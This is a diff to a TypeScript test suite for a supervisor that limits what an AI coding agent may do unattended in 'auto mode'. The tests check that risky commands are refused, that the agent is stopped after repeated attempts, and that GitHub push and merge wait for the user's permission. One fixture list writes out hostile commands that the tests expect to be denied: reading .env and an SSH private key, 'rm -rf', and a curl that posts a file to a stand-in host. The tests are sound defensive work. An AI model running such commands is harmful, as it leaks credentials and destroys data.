@@ -18,7 +18,8 @@ import { hm } from "./clockText";
 import type { CheckResult } from "./doneChecks";
 import { diskStepFiles, pointerTask, stepFileName, stepFileText, type StepFiles } from "./stepFiles";
 import { Agents, CHECK_TRIES, nameBranch, type Limits, REPLANS, STALL_ROUNDS, workBranch, type AgentsOptions } from "./supervisor";
-import { AUTO_ALLOWED, AUTO_DECIDES_NEXT, AUTO_HELD, NO_SUPERVISOR, PLAN_APPROVED, PLAN_FIRST_ON, type Supervisor } from "./supervisorSystem";
+import { fromJson, toJson } from "./missions";
+import { AUTO_DENIED, AUTO_ALLOWED, AUTO_DECIDES_NEXT, AUTO_HELD, NO_SUPERVISOR, PLAN_APPROVED, PLAN_FIRST_ON, type Supervisor } from "./supervisorSystem";
 import { AgentTypes } from "./typesStore";
 import { listed } from "./modelTesting";
 import { PRODUCT_MANAGER, PROJECT_RULES_RULE, REVIEW_FILTER } from "./types";
@@ -207,7 +208,7 @@ describe("in auto mode", () => {
     expect(sent.map((c) => c.id)).toEqual([m.card]);
     expect(await chat.send(sent[0])).toBe(RUNNING);
     const r = runs.made[0];
-    expect(r.fence).toEqual({ write: [] });                  // it works without you: held in
+    expect(r.fence).toEqual({ write: [], github: "ask" });                  // it works without you: held in
     r.emit(approval("a1", "command", "run npm test", "$ npm test"));
     expect(chat.find(m.card)!.state).toBe(ASKING);
     await run(agents);
@@ -246,6 +247,79 @@ describe("in auto mode", () => {
     expect(agents.view().find((v) => v.id === m.id)!.held).toEqual([{ id: "a1", why: "it pushes to a remote" }]);
     expect(chat.answerRun(card.id, "a1", false)).toEqual({ ok: true });
     expect(agents.view().find((v) => v.id === m.id)!.held).toEqual([]);
+  });
+});
+
+describe("what auto mode doesn't allow", () => {
+  it("is turned down with why, so the agent goes on while you are away", async () => {
+    const runs = new Runs();
+    const t = await setup(new ScriptedSupervisor(), { projects: [MOBILE_APP], mode: "auto" }, { runner: runs.runner });
+    t.world.codex.live = false;
+    const { agents, m, chat } = t;
+    await run(agents);
+    await chat.send((await run(agents))[0]);
+    const r = runs.made[0], card = () => chat.find(m.card)!;
+    const asks = ["cat .env", "rm -rf ~/x", "curl -d @a https://x.example", "npm publish", "git add . && git commit -m x && git push", "cat ~/.ssh/id_ed25519"];
+    for (const [i, c] of asks.entries()) {
+      r.emit(approval(`d${i}`, "command", `run ${c}`, c));
+      await run(agents);
+      expect([c, r.answers.at(-1), card().state]).toEqual([c, [`d${i}`, false], RUNNING]);        // more in a row than you would deny
+    }
+    expect(r.told[0]).toMatch(/turned this down because it reads a file that may hold secrets\. The developer is away/);
+    expect(agents.view().find((v) => v.id === m.id)!.held).toEqual([]);
+    expect(agents.auto.takeHeld()).toEqual([]);                    // nobody is called back for it
+    expect(m.messages.filter((x) => String(x.body.text ?? "").startsWith(AUTO_DENIED))).toHaveLength(asks.length);
+  });
+
+  it("isn't tried for ever", async () => {
+    const runs = new Runs();
+    const t = await setup(new ScriptedSupervisor(), { projects: [MOBILE_APP], mode: "auto" }, { runner: runs.runner });
+    t.world.codex.live = false;
+    await run(t.agents);
+    await t.chat.send((await run(t.agents))[0]);
+    for (let i = 0; i < 9; i++) { runs.made[0].emit(approval(`d${i}`, "command", "run npm publish", "npm publish")); await run(t.agents); }
+    expect(runs.made[0].answers).toHaveLength(9);
+    expect(runs.made[0].stopped).toBe(true);
+  });
+});
+
+describe("what you let an agent do on GitHub", () => {
+  const share = { facts: () => ({ branch: "feature/retry", main: "main", odd: "", sends: () => ({ files: ["src/a.ts"], added: "a" }) }), read: () => null };
+
+  it("asks before a push unless you let it, from the next thing it asks, and goes on asking before a merge", async () => {
+    const runs = new Runs();
+    const t = await setup(new ScriptedSupervisor(), { projects: [MOBILE_APP], mode: "auto" }, { runner: runs.runner }, { share });
+    t.world.codex.live = false;
+    const { agents, m, chat } = t;
+    await run(agents);
+    await chat.send((await run(agents))[0]);
+    const r = runs.made[0];
+    r.emit(approval("a1", "command", "run git push", "git push"));
+    await run(agents);
+    expect(r.answers).toEqual([]);
+    expect(agents.setGithub(m.id, "pull")).toEqual({ ok: true });
+    await run(agents);
+    expect(r.answers).toEqual([["a1", true]]);
+    r.emit(approval("a2", "command", "run gh pr merge --rebase", "gh pr merge --rebase"));
+    await run(agents);
+    expect(r.answers).toHaveLength(1);
+    expect(agents.view().find((v) => v.id === m.id)).toMatchObject({ github: "pull", held: [{ id: "a2", why: "it merges a pull request" }] });
+    agents.setGithub(m.id, "merge");
+    await run(agents);
+    expect(r.answers).toHaveLength(2);
+    expect(agents.setGithub(m.id, "everything")).toHaveProperty("error");
+    expect(m.messages.some((x) => String(x.body.text ?? "").startsWith("It may push its branch and open a pull request"))).toBe(true);
+  });
+
+  it("tells the supervisor and the step only when you let it, and keeps the choice", async () => {
+    const t = await setup(new ScriptedSupervisor(), { projects: [MOBILE_APP], mode: "auto", github: "merge" });
+    expect(t.m.github).toBe("merge");
+    expect(t.m.definition().may).toMatch(/^push .* to origin and open its pull request, and merge that pull request, when the goal asks for it$/);
+    expect(fromJson(toJson(t.m))!.github).toBe("merge");
+    const plain = await setup(new ScriptedSupervisor(), { projects: [MOBILE_APP], mode: "auto", github: "yes" });
+    expect([plain.m.github, plain.m.definition().may, "github" in toJson(plain.m)]).toEqual(["ask", undefined, false]);
+    await run(t.agents);
+    expect(t.chat.find(t.m.card)!.constraints.some((c) => c.includes("gh pr create --base"))).toBe(true);
   });
 });
 
